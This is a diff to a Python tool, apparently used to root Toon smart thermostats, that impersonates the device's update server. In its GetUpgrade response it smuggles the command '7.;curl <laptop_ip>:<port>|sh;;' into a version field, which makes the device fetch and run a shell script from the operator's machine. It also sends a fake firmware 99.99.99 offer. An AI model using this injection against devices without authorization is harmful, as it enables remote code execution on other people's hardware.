@@ -319,6 +319,7 @@ class ToonRootRuntime:
         self._dpc_subscriptions_seen = False
         self._payload_delivered = False
         self._upgrade_sent = False
+        self._check_fw_sent = False
         self._fetched_extra_apps: set[str] = set()
         self._sc_server: ThreadingHTTPServer | None = None
         self._pl_server: ThreadingHTTPServer | None = None
@@ -491,9 +492,14 @@ class ToonRootRuntime:
                     f"ver={details['ver'] or '?'}",
                     f"rid={rid}",
                 ]
+                inject_target = (
+                    self.laptop_ip
+                    if int(effective_payload_port) == 80
+                    else f"{self.laptop_ip}:{effective_payload_port}"
+                )
                 self.log(
                     f"31080 >>> GetUpgrade ontvangen ({', '.join(meta_parts)}) -> "
-                    f"injectie: 7.;curl {self.laptop_ip}:{effective_payload_port}|sh;;"
+                    f"injectie: 7.;curl {inject_target}|sh;;"
                 )
                 ver_str = details["ver"]
                 self.set_status("GetUpgrade verstuurd — wacht tot Toon payload ophaalt...")
@@ -507,11 +513,24 @@ class ToonRootRuntime:
             return 200, "application/xml; charset=utf-8", resp
 
         if "action class" in body or "<u:" in body or action != "unknown":
-            resp = make_check_firmware(cn).encode("utf-8")
-            if not is_selftest:
+            with self._lock:
+                should_nudge_fw = (
+                    not is_selftest
+                    and not self._upgrade_sent
+                    and not self._check_fw_sent
+                    and action not in ("getFriendRequests", "getSubscriptions")
+                )
+                if should_nudge_fw:
+                    self._check_fw_sent = True
+            if should_nudge_fw:
+                resp = make_check_firmware(cn).encode("utf-8")
                 self.log(f"31080 Boxtalk ({action}) -> CheckFirmwareUpdate 99.99.99")
                 self._emit_event("boxtalk", action)
-            return 200, "application/xml; charset=utf-8", resp
+                return 200, "application/xml; charset=utf-8", resp
+            if not is_selftest:
+                self.log(f"31080 Boxtalk ({action}) -> 200 OK")
+                self._emit_event("boxtalk", action)
+            return 200, "text/plain; charset=utf-8", b""
 
         if not is_selftest:
             self.log(f"31080 POST {path} -> 200 {{}}")
@@ -528,7 +547,7 @@ class ToonRootRuntime:
             else:
                 port_used = self.payload_port
             host = self.laptop_ip
-        base_url = f"http://{host}:{port_used}"
+        base_url = f"http://{host}" if int(port_used) == 80 else f"http://{host}:{port_used}"
         normalized = raw_cmd.replace("\r\n", "\n").replace("\r", "\n").rstrip()
         return normalized.replace(PAYLOAD_BASE_URL_TOKEN, base_url) + "\n"
 
